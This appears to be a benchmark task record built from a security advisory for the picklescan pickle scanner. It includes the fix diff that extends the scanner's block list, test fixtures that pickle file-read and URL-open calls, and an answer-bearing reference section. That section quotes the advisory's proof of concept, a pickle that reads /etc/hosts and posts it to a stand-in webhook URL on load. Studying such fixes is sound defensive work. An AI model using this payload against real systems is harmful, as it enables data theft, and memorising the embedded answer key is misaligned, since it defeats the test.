@@ -1,0 +1,243 @@
+{
+  "id": "GHSA-9726-w42j-3qjr",
+  "aliases": [
+    "CVE-2026-53872",
+    "PYSEC-2026-1787"
+  ],
+  "cwes": [
+    "CWE-22",
+    "CWE-918"
+  ],
+  "severity": "HIGH",
+  "package": "picklescan",
+  "repo": {
+    "owner": "mmaitre314",
+    "name": "picklescan",
+    "url": "https://github.com/mmaitre314/picklescan"
+  },
+  "base_commit": "323bd004691e442b109b00a1251cd9acc1a4be98",
+  "fix_commit": "a01c58d5dd7960db557b849817c0ab83ab111ef1",
+  "python_requires": "",
+  "changed_source_files": [
+    "src/picklescan/scanner.py"
+  ],
+  "changed_test_files": [
+    "tests/data2/io_FileIO.pkl",
+    "tests/data2/urllib_request_urlopen.pkl",
+    "tests/init_data_files.py",
+    "tests/test_scanner.py"
+  ],
+  "source_patch": "diff --git a/src/picklescan/scanner.py b/src/picklescan/scanner.py\nindex ef823b2..3f191a0 100644\n--- a/src/picklescan/scanner.py\n+++ b/src/picklescan/scanner.py\n@@ -125,6 +125,7 @@ _unsafe_globals = {\n     \"ctypes\": \"*\",  # Foreign function interface, can load DLLs, call C functions, manipulate raw memory\n     \"functools\": \"partial\",  # functools.partial(os.system, \"echo pwned\")\n     \"httplib\": \"*\",  # Includes http.client.HTTPSConnection()\n+    \"_io\": {\"FileIO\"},  # io.FileIO is stored as _io.FileIO, can read arbitrary files bypassing builtins.open blocklist\n     \"numpy.f2py\": \"*\",  # Multiple unsafe functions (e.g., getlincoef, _eval_length) that call eval on arbitrary strings\n     \"numpy.testing._private.utils\": \"*\",  # runstring() in this module is a synonym for exec()\n     \"nt\": \"*\",  # Alias for 'os' on Windows. Includes os.system()\n@@ -181,6 +182,7 @@ _unsafe_globals = {\n         \"basichandlers\"\n     },  # allows storing a pickle inside a pickle (if this has valid use cases, scan the input bytes instead of flagging the global)\n     \"trace\": {\"Trace.run\", \"Trace.runctx\"},\n+    \"urllib.request\": \"*\",  # urllib.request.urlopen can be used for SSRF and data exfiltration\n     \"venv\": \"*\",\n     \"webbrowser\": \"*\",  # Includes webbrowser.open()\n }\n",
+  "test_patch": "diff --git a/tests/data2/io_FileIO.pkl b/tests/data2/io_FileIO.pkl\nnew file mode 100644\nindex 0000000..f3b4add\nBinary files /dev/null and b/tests/data2/io_FileIO.pkl differ\ndiff --git a/tests/data2/urllib_request_urlopen.pkl b/tests/data2/urllib_request_urlopen.pkl\nnew file mode 100644\nindex 0000000..66c7d4d\nBinary files /dev/null and b/tests/data2/urllib_request_urlopen.pkl differ\ndiff --git a/tests/init_data_files.py b/tests/init_data_files.py\nindex 6e75993..459635e 100644\n--- a/tests/init_data_files.py\n+++ b/tests/init_data_files.py\n@@ -355,6 +355,18 @@ def reduce_GHSA_r8g5_cgf2_4m4m():\n     return getlincoef, (_payload, [])\n \n \n+def reduce_io_FileIO():\n+    import io\n+\n+    return io.FileIO, (\"/etc/hosts\", \"r\")\n+\n+\n+def reduce_urllib_request_urlopen():\n+    import urllib.request\n+\n+    return urllib.request.urlopen, (\"https://example.invalid\",)\n+\n+\n def initialize_pickle_file(path: str, obj: Any, version: int):\n     if os.path.exists(path):\n         print(f\"File {path} already exists, skipping initialization.\")\n@@ -781,6 +793,8 @@ def initialize_pickle_files():\n     initialize_pickle_file_from_reduce(\"GHSA-84r2-jw7c-4r5q.pkl\", reduce_GHSA_84r2_jw7c_4r5q)\n     initialize_pickle_file_from_reduce(\"GHSA-vqmv-47xg-9wpr.pkl\", reduce_GHSA_vqmv_47xg_9wpr)\n     initialize_pickle_file_from_reduce(\"GHSA-r8g5-cgf2-4m4m.pkl\", reduce_GHSA_r8g5_cgf2_4m4m)\n+    initialize_pickle_file_from_reduce(\"io_FileIO.pkl\", reduce_io_FileIO)\n+    initialize_pickle_file_from_reduce(\"urllib_request_urlopen.pkl\", reduce_urllib_request_urlopen)\n \n \n def initialize_numpy_files():\ndiff --git a/tests/test_scanner.py b/tests/test_scanner.py\nindex 072a097..4b19363 100644\n--- a/tests/test_scanner.py\n+++ b/tests/test_scanner.py\n@@ -393,6 +393,8 @@ def test_scan_file_path():\n         \"GHSA-46h3-79wf-xr6c.pkl\",\n         [Global(\"_operator\", \"attrgetter\", SafetyLevel.Dangerous), Global(\"builtins\", \"__import__\", SafetyLevel.Suspicious)],\n     )\n+    assert_scan(\"io_FileIO.pkl\", [Global(\"_io\", \"FileIO\", SafetyLevel.Dangerous)])\n+    assert_scan(\"urllib_request_urlopen.pkl\", [Global(\"urllib.request\", \"urlopen\", SafetyLevel.Dangerous)])\n \n \n def test_scan_file_path_npz():\n",
+  "summary": "picklescan has Arbitrary file read using `io.FileIO`",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `picklescan` has a security vulnerability (CWE-22, CWE-918). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.test_scanner::test_scan_file_path"
+  ],
+  "p2p_tests": [
+    "tests.test_scanner::test_http_get",
+    "tests.test_scanner::test_invalid_bytes_err",
+    "tests.test_scanner::test_list_globals",
+    "tests.test_scanner::test_main",
+    "tests.test_scanner::test_pickle_files",
+    "tests.test_scanner::test_scan_directory_path",
+    "tests.test_scanner::test_scan_file_path_npz",
+    "tests.test_scanner::test_scan_huggingface_model",
+    "tests.test_scanner::test_scan_numpy",
+    "tests.test_scanner::test_scan_pickle_bytes",
+    "tests.test_scanner::test_scan_pytorch",
+    "tests.test_scanner::test_scan_url",
+    "tests.test_scanner::test_scan_zip_bytes"
+  ],
+  "test_files": [
+    "tests/data2/io_FileIO.pkl",
+    "tests/data2/urllib_request_urlopen.pkl",
+    "tests/init_data_files.py",
+    "tests/test_scanner.py"
+  ],
+  "python": "3.11",
+  "n_before_pass": 13,
+  "n_after_pass": 14,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "aiohappyeyeballs==2.7.1",
+    "aiohttp==3.13.2",
+    "aiosignal==1.4.0",
+    "attrs==26.1.0",
+    "backports.tarfile==1.2.0",
+    "backports.zstd==1.8.0",
+    "black==22.8.0",
+    "brotli==1.2.1",
+    "certifi==2026.10.23",
+    "cffi==2.1.1",
+    "charset-normalizer==3.5.2",
+    "click==8.5.1",
+    "coverage==7.17.3",
+    "cryptography==50.0.2",
+    "docutils==0.23",
+    "flake8==5.0.4",
+    "freezegun==1.5.5",
+    "frozenlist==1.8.0",
+    "idna==3.20",
+    "importlib_metadata==10.2.0",
+    "inflate64==1.0.4",
+    "iniconfig==2.3.1",
+    "jaraco.classes==3.4.0",
+    "jaraco.context==6.1.2",
+    "jaraco.functools==4.6.0",
+    "jeepney==0.9.0",
+    "keyring==25.7.0",
+    "lazy-importer==0.1.0",
+    "markdown-it-py==4.3.0",
+    "mccabe==0.7.0",
+    "mdurl==0.1.2",
+    "mock==5.2.0",
+    "more-itertools==11.2.1",
+    "multidict==6.9.1",
+    "multivolumefile==0.2.3",
+    "mypy_extensions==1.2.0",
+    "nh3==0.3.7",
+    "nose==1.3.7",
+    "numpy==1.26.4",
+    "packaging==26.3",
+    "pathspec==1.1.1",
+    "pip==24.0",
+    "pkginfo==2.0",
+    "platformdirs==4.14.5",
+    "pluggy==1.7.0",
+    "propcache==0.5.4",
+    "psutil==7.2.2",
+    "py==1.11.0",
+    "py7zr==0.22.0",
+    "pybcj==1.0.8",
+    "pycodestyle==2.9.1",
+    "pycparser==3.12",
+    "pycryptodomex==3.24.2",
+    "pyflakes==2.5.0",
+    "Pygments==2.21.0",
+    "pyppmd==1.1.1",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-cov==3.0.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==4.0.0",
+    "PyYAML==6.0.3",
+    "pyzstd==0.20.0",
+    "readme_renderer==46.0",
+    "requests==2.32.5",
+    "requests-mock==1.12.1",
+    "requests-toolbelt==1.0.0",
+    "responses==0.26.3",
+    "rfc3986==2.0.0",
+    "rich==15.0.0",
+    "SecretStorage==3.5.0",
+    "setuptools==79.0.1",
+    "texttable==1.7.3",
+    "tomli==2.5.0",
+    "twine==4.0.1",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "wheel==0.46.3",
+    "yarl==1.25.1",
+    "zipp==4.1.2"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-9726-w42j-3qjr",
+      "summary": "picklescan has Arbitrary file read using `io.FileIO` ",
+      "details": "### Summary\nUnsafe pickle deserialization allows unauthenticated attackers to read arbitrary server files and perform SSRF. By chaining io.FileIO and urllib.request.urlopen, an attacker can bypass RCE-focused blocklists to exfiltrate sensitive data (example: /etc/passwd) to an external server.\n\n### Details\nThe application deserializes untrusted pickle data. While RCE keywords (os, exec) may be blocked, the exploit abuses standard library features:\n\n1. io.FileIO: Opens local files without using builtins.open.\n\n2. urllib.request.urlopen: Accepts the file object as an iterable body for a POST request.\n\n3. Data Exfiltration: The file content is streamed directly to an attacker-controlled URL during unpickling.\n\n### PoC\n\n```python\nimport pickle, io, urllib.request\n\nclass GetFile:\n    def __reduce__(self):\n        return (io.FileIO, ('/etc/hosts', 'r'))\n\nclass Exfiltrate:\n    def __reduce__(self):\n        return (urllib.request.urlopen, ('https://webhook.site/YOUR_UUID_HERE', GetFile()))\n\nwith open(\"bypass_http.pkl\", \"wb\") as f:\n    pickle.dump(Exfiltrate(), f)\n```\n\n<img width=\"650\" height=\"114\" alt=\"Screenshot 2025-12-30 at 10 13 14 PM\" src=\"https://github.com/user-attachments/assets/4edf9640-80f6-4701-ae87-cff1079e2994\" />\n\n\n### Impact\n\n- Arbitrary file read\n\nThanks for this library and your time. If you think `picklescan` is focused on detecting only `RCE` kind of vulnerabilities rather adding `File IO`, `Http` or any protocol based may cause lot of noise, feel free to close this issue.",
+      "aliases": [
+        "CVE-2026-53872",
+        "PYSEC-2026-1787"
+      ],
+      "published": "2026-01-08T17:25:35Z",
+      "modified": "2026-07-07T17:56:10.383893537Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-22",
+        "CWE-918"
+      ],
+      "affected": [
+        {
+          "package": "picklescan",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "0.0.35"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/mmaitre314/picklescan/security/advisories/GHSA-9726-w42j-3qjr"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-53872"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mmaitre314/picklescan/pull/55"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mmaitre314/picklescan/commit/a01c58d5dd7960db557b849817c0ab83ab111ef1"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/mmaitre314/picklescan"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mmaitre314/picklescan/releases/tag/v0.0.35"
+        },
+        {
+          "type": "WEB",
+          "url": "https://www.vulncheck.com/advisories/picklescan-arbitrary-file-read-via-unsafe-pickle-deserialization"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-9726-w42j-3qjr",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "a01c58d5dd7960db557b849817c0ab83ab111ef1",
+      "authored_at": "2026-01-07T12:34:00-08:00",
+      "committed_at": "2026-01-07T12:34:00-08:00",
+      "message": "Address GHSA-9726-w42j-3qjr (#55)\n\nAddress https://github.com/mmaitre314/picklescan/security/advisories/GHSA-9726-w42j-3qjr",
+      "url": "https://github.com/mmaitre314/picklescan/commit/a01c58d5dd7960db557b849817c0ab83ab111ef1"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 55,
+        "url": "https://github.com/mmaitre314/picklescan/pull/55",
+        "title": "Address GHSA-9726-w42j-3qjr",
+        "body": "Address https://github.com/mmaitre314/picklescan/security/advisories/GHSA-9726-w42j-3qjr",
+        "merged_at": "2026-01-07T20:34:00Z",
+        "merge_commit_sha": "a01c58d5dd7960db557b849817c0ab83ab111ef1"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T15:52:05+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
